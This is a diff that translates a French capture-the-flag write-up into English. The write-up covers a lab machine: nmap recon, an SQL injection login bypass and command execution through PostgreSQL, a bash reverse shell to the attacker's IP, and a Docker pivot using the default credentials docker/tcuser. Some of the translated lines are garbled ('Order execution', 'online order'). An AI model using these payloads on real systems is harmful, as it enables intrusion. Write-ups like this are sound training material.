@@ -34,21 +34,21 @@ layout:
 
 ## Reconnaissance:
 
-**Création de l'espace de travail :**
+**Workspace Setup:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+Set up the workspace by creating three folders to store important content, exploits, and Nmap reconnaissance results.
 
 <figure><img src="../../../.gitbook/assets/image (1044).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Check VPN connectivity to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (1045).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Open Port Discovery with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Enumerate open ports and export the results to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.10.236 -oG allPorts
@@ -56,15 +56,15 @@ nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.10.236 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/{3EAF087B-1B17-48E9-BBB4-A6EC798A7D60}.png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractPorts:**
+**Open Port Analysis with extractPorts:**
 
-Utilisation de la fonction extractPorts pour afficher de manière synthétique les ports ouverts et les copier dans le presse-papiers.
+Using the extractPorts function to in a concise format display open ports and copy them to the clipboard.
 
 <figure><img src="../../../.gitbook/assets/image (1046).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Scan de la version des ports avec Nmap:**
+**Port Version Scan with Nmap:**
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Use Nmap to scan service versions and save the output in the "targeted" file:
 
 ```bash
 nmap -sCV -p21,22,135,139,443,445,5985,47001,49664,49665,49666,49667,49668,49669 10.10.10.236 -oN targeted
@@ -72,16 +72,16 @@ nmap -sCV -p21,22,135,139,443,445,5985,47001,49664,49665,49666,49667,49668,49669
 
 <figure><img src="../../../.gitbook/assets/{ECE323DA-7EB5-416B-8335-F13EDDAECD0B}.png" alt=""><figcaption></figcaption></figure>
 
-Pour résoudre les noms de domaine en adresses IP via DNS, on insère dans le fichier `/etc/hosts` le nom de domaine associé à son adresse IP
+To resolve domain names to IP addresses via DNS, the domain name associated with its IP address is inserted into the `/etc/hosts` file
 
 <figure><img src="../../../.gitbook/assets/{3B388FCB-E62E-4EA1-96EC-43C5A7559C85}.png" alt="" width="563"><figcaption></figcaption></figure>
 
 ### **Port 21 (FTP)**
 
-Le port FTP est accessible avec l’utilisateur `anonymous`. Un fichier nommé `docker-toolbox.exe` y est présent. Ce fichier pourrait fournir des indices sur une éventuelle exploitation de Docker.
+The FTP port is accessible with the user `anonymous`. There is a file called `docker-toolbox.exe`. This file could provide clues on possible Docker operation.
 
 {% hint style="info" %}
-Docker-Toolbox est un ensemble d'outils utilisés pour gérer des conteneurs Docker sur des environnements plus anciens ou non compatibles avec Docker Desktop.
+Docker-Toolbox is a set of tools used to manage Docker containers on older or non-Docker Desktop environments.
 {% endhint %}
 
 <figure><img src="../../../.gitbook/assets/image (1047).png" alt="" width="563"><figcaption></figcaption></figure>
@@ -98,17 +98,17 @@ Docker-Toolbox est un ensemble d'outils utilisés pour gérer des conteneurs Doc
 
 <figure><img src="../../../.gitbook/assets/{B9CBC96F-6AEC-444D-8843-C0A90020E1B2}.png" alt=""><figcaption></figcaption></figure>
 
-Après investigation, le site hébergé propose un panneau d’administration accessible via `admin.megalogistic.com`.
+After investigation, the hosted site offers an administration panel accessible via `admin.megalogistic.com`.
 
 <figure><img src="../../../.gitbook/assets/{0F089FC8-BDAE-4B9F-8623-DEBCFAAA9D87}.png" alt=""><figcaption></figcaption></figure>
 
 ## Vulnerability PostgreSQL Injection:
 
 {% hint style="info" %}
-PostgreSQL est un système de gestion de base de données relationnelle orienté objet puissant et open source qui est capable de prendre en charge en toute sécurité les charges de travail de données les plus complexes.
+PostgreSQL is a powerful, open source, relational database management system that can safely support the most complex data workloads.
 {% endhint %}
 
-Lors de la soumission de ces identifiants :
+When submitting these credentials:
 
 ```sql
 username: '
@@ -128,27 +128,27 @@ username: ' OR 1=1-- -
 password: anything
 ```
 
-On obtient accès au panel Dashboard administrateur.
+We get access to the Dashboard admin panel.
 
 <figure><img src="../../../.gitbook/assets/{B5732733-7A5A-4533-A5EB-165C5D0D4085}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-Interceptez les requêtes avec **Burp Suite** et utilisez des ressources comme **HackTricks** pour ajuster les injections.
+Intercept queries with **Burp Suite** and use resources like **HackTricks** to adjust injections.
 
 <figure><img src="../../../.gitbook/assets/{255A6A53-EE6A-4BA4-B3EA-EB9D3732C747}.png" alt=""><figcaption></figcaption></figure>
 
 {% embed url="https://book.hacktricks.xyz/pentesting-web/sql-injection/postgresql-injection" %}
 
-#### Pour tester si l'injection permet l'exécution de commandes, utilisez :
+#### To test if the injection allows the execution of commands, use:
 
 `;select pg_sleep(10);-- -`
 
-Si la réponse tarde 10 secondes, l'injection est exploitable.
+If the response delays 10 seconds, the injection is usable.
 
 <figure><img src="../../../.gitbook/assets/image (1048).png" alt=""><figcaption></figcaption></figure>
 
-### **Exécution de commandes**
+### **Order execution**
 
-Voici un exemple pour obtenir une commande en ligne (RCE) :
+Here is an example of how to get an online order:
 
 ```sql
 DROP TABLE IF EXISTS cmd_exec;
@@ -158,14 +158,14 @@ SELECT * FROM cmd_exec;
 DROP TABLE IF EXISTS cmd_exec;
 ```
 
-Créez un fichier `index.html` contenant :
+Create a `index.html` file containing:
 
 ```bash
 #!/bin/bash
 bash -i >& /dev/tcp/10.10.14.3/443 0>&1
 ```
 
-Lancez un serveur HTTP :
+Run an HTTP server:
 
 ```bash
 python3 -m http.server 80
@@ -202,54 +202,54 @@ export SHELL=bash
 stty rows 44 columns 184
 ```
 
-#### Cela permettra de travailler de manière beaucoup plus efficace et surtout plus confortable. <a href="#cela-permettra-de-travailler-de-maniere-beaucoup-plus-efficace-et-surtout-plus-confortable" id="cela-permettra-de-travailler-de-maniere-beaucoup-plus-efficace-et-surtout-plus-confortable"></a>
+#### This will make it possible to work much more efficiently and above all more comfortable. <a href="#cela-permettra-de-travailler-de-maniere-beaucoup-plus-efficace-et-surtout-plus-confortable" id="cela-permettra-de-travailler-de-maniere-beaucoup-plus-efficace-et-surtout-plus-confortable"></a>
 
-## Élevation de privilège:
+## Privilege raising:
 
 ### Pivoting Docker
 
 {% hint style="info" %}
-Lors de la phase de reconnaissance, nous avons identifié que notre machine Windows n'était pas directement accessible. Cependant, nous avons pu nous connecter à une machine Windows contenue dans un conteneur Docker, avec l'adresse IP `172.17.0.2` et la passerelle `172.17.0.1`. Nous allons maintenant tenter de pivoter via ce conteneur pour escalader nos privilèges.
+During the recognition phase, we identified that our Windows machine was not directly accessible. However, we were able to connect to a Windows machine contained in a Docker container, with the IP address `172.17.0.2` and the `172.17.0.1` gateway. We will now try to rotate via this container to climb our privileges.
 {% endhint %}
 
 <figure><img src="../../../.gitbook/assets/{3258557B-B4F2-4243-A48E-27558C95013C}.png" alt=""><figcaption></figcaption></figure>
 
 <figure><img src="../../../.gitbook/assets/image (1039).png" alt=""><figcaption></figcaption></figure>
 
-### **Vérification du port SSH**
+### **SSH port verification**
 
-Premièrement, nous devons vérifier si le port SSH (22) est ouvert sur la passerelle Docker (172.17.0.1). Nous utilisons une simple commande pour cela :
+First, we need to check whether the SSH (22) port is open on the Docker gateway (172.17.0.1). We use a simple order for this:
 
 ```bash
 echo ' ' > /dev/tcp/172.17.0.1/22 && echo "[+] SSH Open" || echo "[-] SSH Closed"
 ```
 
-Le port 22 est ouvert, ce qui signifie que nous pouvons tenter une connexion SSH à la machine dans le conteneur.
+Port 22 is open, which means we can try a SSH connection to the machine in the container.
 
 <figure><img src="../../../.gitbook/assets/{EAD9A15E-3058-4E82-9767-81350E98F8C8}.png" alt=""><figcaption></figcaption></figure>
 
-#### **Connexion avec les identifiants par défaut Docker Toolbox**
+#### **Log in with the default Docker Toolbox credentials**
 
-Les identifiants par défaut pour Docker Toolbox sont les suivants :
+The default IDs for Docker Toolbox are:
 
 * **Utilisateur** : `docker`
-* **Mot de passe** : `tcuser`
+* **Password**: `tcuser`
 
-Nous tentons maintenant de nous connecter au conteneur via SSH en utilisant ces informations. Une fois connectés à la machine, nous remarquons que nous avons accès à la racine du conteneur avec l'utilisateur `docker`.
+We now try to connect to the container via SSH using this information. Once connected to the machine, we notice that we have access to the root of the container with user `docker`.
 
 <figure><img src="../../../.gitbook/assets/image (1040).png" alt=""><figcaption></figcaption></figure>
 
-#### **Exploration du système de fichiers**
+#### **Exploration of the file system**
 
-Dans le répertoire racine, nous trouvons un dossier nommé **c**, qui contient un sous-dossier **users**. À l'intérieur de **users**, il y a un dossier **Desktop** appartenant à l'utilisateur **Administrator**. Cela peut signifier que l'utilisateur `docker` dispose de privilèges suffisants pour accéder à des données sensibles de l'utilisateur **Administrator**, ce qui est une bonne piste pour l'élévation de privilèges.
+In the root directory we find a folder named **c**, which contains a subfolder **users**. Inside **users** there is a **Desktop** folder belonging to the user **Administrator**. This may mean that the user `docker` has sufficient privileges to access sensitive data from the user **Administrator**, which is a good track for increasing privileges.
 
 <figure><img src="../../../.gitbook/assets/image (1042).png" alt=""><figcaption></figcaption></figure>
 
 ### Flag user.txt :)
 
-#### **Recherche du fichier `user.txt` (flag utilisateur)**
+#### **Search `user.txt` (user flag)**
 
-Nous allons maintenant chercher le fichier `user.txt`, qui est souvent utilisé pour marquer l'accès réussi d'un utilisateur sur une machine. Utilisons la commande suivante pour rechercher ce fichier dans l'ensemble du système de fichiers :
+We will now look for the `user.txt` file, which is often used to mark a user's successful access to a machine. Let's use the following command to search for this file throughout the file system:
 
 ```bash
 find / -name user.txt 2>/dev/null
@@ -257,11 +257,11 @@ find / -name user.txt 2>/dev/null
 
 <figure><img src="../../../.gitbook/assets/image (1043).png" alt=""><figcaption></figcaption></figure>
 
-Nous localisons le fichier **user.txt** dans un répertoire accessible, ce qui nous donne un premier indice de réussite dans notre exploitation.
+We locate the **user.txt** file in an accessible directory, which gives us a first sign of success in our operation.
 
 ### Flag root.txt :)
 
-Une fois le flag utilisateur trouvé, nous cherchons le fichier **root.txt**, qui est généralement situé dans le répertoire de l'utilisateur **Administrator**.
+Once the user flag is found, we look for the **root.txt** file, which is usually located in the user directory **Administrator**.
 
 <figure><img src="../../../.gitbook/assets/image (1041).png" alt="" width="563"><figcaption></figcaption></figure>
 
